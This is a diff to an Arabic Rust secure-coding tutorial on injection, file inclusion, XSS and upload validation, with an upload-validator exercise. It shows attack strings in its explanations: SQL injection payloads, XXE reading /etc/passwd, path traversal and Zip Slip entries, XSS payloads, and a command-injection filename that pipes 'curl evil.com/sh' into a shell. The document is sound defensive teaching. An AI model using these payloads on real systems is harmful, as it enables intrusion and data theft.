@@ -107,9 +107,9 @@ fn run_pdf_info(safe_file: &std::path::Path) -> std::io::Result<std::process::Ou
         .output()
 }
 
-// ✅ تعقيم HTML الغني (Rich Text) عبر ammonia بقائمة بيضاء صارمة بدل Regex
+// ✅ تعقيم HTML الغني (Rich Text) عبر ammonia بقائمة بيضاء صارمة تبدأ فارغة بدل Regex
 fn sanitize_user_html(dirty: &str) -> String {
-    ammonia::Builder::default()
+    ammonia::Builder::empty()
         .add_tags(&["b", "i", "code", "p"])
         .clean(dirty)
         .to_string()
@@ -143,8 +143,10 @@ fn main() {
 
 ## تشريح ثغرات الحقن وتنفيذ الشيفرات ورفع الملفات
 
-### 1. حقن `SQL` الأعمى وحقن `NoSQL` / `LDAP` / `XPath`
+### 1. حقن `SQL` (`Union` / `Error` / `Blind`) وحقن `NoSQL` / `LDAP` / `XPath`
 
+- **`Union-based SQLi`:** عندما تعود نتائج الاستعلام مباشرةً في الصفحة، يدمج المهاجم استعلامًا ثانيًا عبر `' UNION SELECT username, password_hash FROM users--` (بعد مطابقة عدد الأعمدة وأنواعها) لسحب جداول كاملة في استجابة واحدة.
+- **`Error-based SQLi`:** عندما يعرض الخادم أخطاء قاعدة البيانات الخام، يجبر المهاجم القاعدة على إطلاق خطأ تحويل نوع يحمل البيانات السرية داخل رسالة الخطأ مثل `' AND 1=CAST((SELECT current_user) AS INT)--`.
 - **`Boolean-based Blind SQLi`:** لا يعرض التطبيق أخطاء SQL ولا نتائج الاستعلام، لكنه يغيّر استجابته (مثل `200 OK` مقابل `404` أو «موجود» مقابل «غير موجود») عند حقن شرط منطقي مثل `' AND SUBSTRING((SELECT password FROM users LIMIT 1),1,1)='a'--` فيستخرج المهاجم البيانات حرفًا بحرف.
 - **`Time-based Blind SQLi`:** عندما تكون الاستجابة متطابقة دائمًا، يحقن المهاجم تأخيرًا شرطيًا مثل `'; SELECT CASE WHEN (1=1) THEN pg_sleep(5) ELSE pg_sleep(0) END--` ويقيس زمن الاستجابة لاستخراج القاعدة كاملة.
 - **الدفاع في Rust:** استخدام الاستعلامات المعلَّمة (`sqlx::query!` أو `libsql::params!`) لكل قيمة، و`enum` مغلق لكل اسم عمود/جدول/اتجاه ترتيب (`ASC`/`DESC`).
@@ -159,9 +161,10 @@ fn main() {
 | **`Command Injection`** | استدعاء `sh -c "convert " + filename`؛ فيرسل المهاجم `a.png; curl evil.com/sh \| sh` | استخدام `std::process::Command::new("/usr/bin/convert").arg("--").arg(path)` دون `sh -c` أبدًا (يمرر الوسائط مباشرة إلى `execve` بلا تفسير غلاف) |
 | **`XXE`** (الكيانات الخارجية في XML) | حقن `<!DOCTYPE x [<!ENTITY f SYSTEM "file:///etc/passwd">]><r>&f;</r>` لقراءة ملفات الخادم أو تنفيذ SSRF أو هجوم **Billion Laughs** (DoS) | استخدام محلّلات XML آمنة افتراضيًا في Rust مثل **`quick-xml`** أو **`roxmltree`** (لا تحل الكيانات الخارجية ولا تقرأ الملفات/الشبكة افتراضيًا) وتعطيل DTD تمامًا |
 
-### 3. اجتياز المسار (`Path Traversal`) وانزلاق الأرشيف (`Zip Slip`)
+### 3. اجتياز المسار (`Path Traversal`)، التضمين المحلي للملفات (`LFI`)، وانزلاق الأرشيف (`Zip Slip`)
 
 - **`Path Traversal`:** إرسال `../../../../etc/passwd` أو `%2e%2e%2f` لقراءة ملفات خارج الدليل المسموح.
+- **التضمين المحلي للملفات (`Local File Inclusion — LFI`):** تمرير معامل مستخدم (مثل `?lang=../../etc/passwd` أو `?template=...`) لتحديد ملف يُقرأ أو يُضمَّن في الاستجابة/القالب، ما يكشف أسرار النظام (مثل `/proc/self/environ`) أو يرقى إلى `RCE` عبر تسميم السجلات (`Log Poisoning`). في Rust، لا تمرّر مسارًا خامًا إلى `fs::read`؛ حوّل المعامل إلى **`enum` قائمة بيضاء مغلقة** (مثل `Locale::Ar | Locale::En`) أو قيّده عبر `safe_enclosed_join` + `canonicalize` + `cap-std`.
 - **`Zip Slip`:** ملف `.zip` أو `.tar` يحوي مدخلًا باسم `../../../../var/www/shell.php` أو رابطًا رمزيًا (`Symlink`) يشير إلى `/etc/cron.d/`؛ عند فك الضغط الساذج يكتب المهاجم فوق ملفات النظام!
 - **الدفاع في Rust:** استخدام `zip::ZipFile::enclosed_name()` (التي ترفض `..` والمسارات المطلقة)، رفض الروابط الرمزية (`!file.is_symlink()`)، والتحقق بعد `fs::canonicalize()` أن المسار النهائي يبدأ بـ `canonical_base` (`starts_with`)، أو استخدام حزمة `cap-std` القائمة على القدرات (`Capability-Based FS`).
 
@@ -173,6 +176,7 @@ fn main() {
 | **`Reflected XSS`** | عكس معامل من الرابط (`?q=<script>...`) مباشرة في صفحة HTML | عدم حقن أي مدخل خام في HTML؛ تعيين `Content-Type: application/json` + `X-Content-Type-Options: nosniff` في واجهات API |
 | **`DOM XSS`** | شيفرة JavaScript في المتصفح تكتب `location.hash` داخل `innerHTML` أو `eval` أو `document.write` دون مرور بالخادم | استخدام `textContent` بدل `innerHTML`، وتفعيل **Trusted Types** في `CSP` |
 | **`Stored XSS via File Extension` (`.docx` / `SVG`)** | رفع ملف **SVG** يحوي `<script>` أو `<svg onload=alert(1)>` أو أرشيف **`.docx`** (وهو ZIP يحوي XML) يُقدَّم بنفس الأصل (`same-origin`) فيُنفّذه المتصفح كصفحة نشطة! | تقديم الملفات المرفوعة من **نطاق معزول منفصل (`usercontent.example-cdn.com`)** + `Content-Disposition: attachment` + `X-Content-Type-Options: nosniff` + `Content-Security-Policy: default-src 'none'; sandbox` |
+| **`Stored XSS via CSRF`** | إجبار الضحية أو المشرف عبر `CSRF` على حفظ حمولة `XSS` في ملف شخصي أو إعداد نظام، أو تصعيد `Self-XSS` (راجع [6.3 أنماط هجوم CSRF](03-csrf-clickjacking-cors-and-cswsh.md)) | دمج حماية `CSRF` (`HMAC Double-Submit` / `Synchronizer Token`) مع ترميز المخرجات السياقي و`CSP` الصارم |
 | **`XSS with CSP Bypass`** | تجاوز سياسة `CSP` ضعيفة تحتوي `'unsafe-inline'` أو قائمة بيضاء لنطاقات CDN تستضيف نقاط **JSONP** أو مكتبات Angular قديمة (`https://cdn.example.com/jsonp?callback=alert`) | استخدام **Strict CSP** مبني على **`nonce-<CSPRNG>`** عشوائي لكل طلب أو **`sha256-...`** + `'strict-dynamic'` و`object-src 'none'` و`base-uri 'none'` (بلا `'unsafe-inline'` وبلا قوائم نطاقات CDN عريضة) |
 | **`XSS WAF Bypass`** | تجاوز مرشّحات Regex/WAF عبر الترميز المزدوج، أحرف التحكم، أو **Mutation XSS (`mXSS`)** حيث يعيد محلّل HTML في المتصفح تشكيل وسم بريء مثل `<math><mtext><style>` إلى `<script>` | **لا تعتمد على WAF كخط دفاع أول**؛ عالج الجذر بترميز سياقي صارم + تعقيم مبني على محلّل HTML5 حقيقي (`ammonia` المبنية على `html5ever`) |
 
@@ -233,14 +237,20 @@ fn main() {
 ## تحدي
 
 اكتب دالة `validate_upload(filename: &str, bytes: &[u8], max_bytes: usize) -> Result<(&'static str, &'static str), &'static str>` تتحقق من:
-1. حجم الملف لا يتجاوز `max_bytes` وليس فارغًا.
-2. فحص `Magic Bytes` لقبول `PNG` أو `JPEG` فقط (ورفض `SVG`/HTML/Polyglot حتى لو كان الامتداد `.png`).
+1. حجم الملف لا يتجاوز `max_bytes` وليس فارغًا، واسم الملف خالٍ من فواصل المسار (`..`, `/`, `\`).
+2. فحص `Magic Bytes` لقبول `PNG` أو `JPEG` فقط، مع رفض الحمولات متعددة الأوجه (`Polyglot`) التي تُضمّن وسوم سكربت/SVG (مثل `<script` أو `<svg`) داخل بايتات الصورة حتى لو كان الامتداد `.png` (وفي الإنتاج يُضاف إعادة ترميز الصورة عبر حزمة `image`).
 3. إرجاع زوج `(safe_content_type, content_disposition)` حيث تكون `content_disposition` دائمًا `"attachment"` لمنع التنفيذ المباشر في المتصفح.
-اختبر رفع PNG سليم، وملف SVG متخفٍ بامتداد `.png`، وملف يتجاوز الحجم في `main`.
+اختبر رفع PNG سليم، وملف SVG متخفٍ بامتداد `.png`، وملف PNG Polyglot يحوي `<script>`، وملف يتجاوز الحجم في `main`.
 
 <details><summary>الحل المقترح</summary>
 
 ```rust
+fn contains_ascii_case_insensitive(haystack: &[u8], needle: &[u8]) -> bool {
+    haystack
+        .windows(needle.len())
+        .any(|win| win.eq_ignore_ascii_case(needle))
+}
+
 fn validate_upload(
     filename: &str,
     bytes: &[u8],
@@ -251,6 +261,13 @@ fn validate_upload(
     }
     if filename.contains("..") || filename.contains('/') || filename.contains('\\') {
         return Err("invalid filename");
+    }
+    // رفض الحمولات متعددة الأوجه (Polyglot) التي تُخفي وسوم <script> أو <svg> داخل بايتات الصورة
+    // (في الإنتاج: أعد ترميز الصورة عبر حزمة image لتدمير أي بيانات زائدة أو EXIF)
+    if contains_ascii_case_insensitive(bytes, b"<script")
+        || contains_ascii_case_insensitive(bytes, b"<svg")
+    {
+        return Err("polyglot payload rejected");
     }
     if bytes.starts_with(&[0x89, b'P', b'N', b'G', 0x0D, 0x0A, 0x1A, 0x0A]) {
         Ok(("image/png", "attachment"))
@@ -266,6 +283,10 @@ fn main() {
     assert_eq!(validate_upload("avatar.png", &png, 1024), Ok(("image/png", "attachment")));
     // ملف SVG يحاول التخفي بامتداد .png -> مرفوض
     assert!(validate_upload("evil.png", b"<svg onload=alert(1)>", 1024).is_err());
+    // ملف PNG Polyglot يحوي وسم <script> -> مرفوض
+    let mut polyglot = png.to_vec();
+    polyglot.extend_from_slice(b"<ScRiPt>alert(1)</script>");
+    assert!(validate_upload("poly.png", &polyglot, 1024).is_err());
     // ملف يتجاوز السقف -> مرفوض
     assert!(validate_upload("big.png", &png, 4).is_err());
     println!("Upload validator verified");
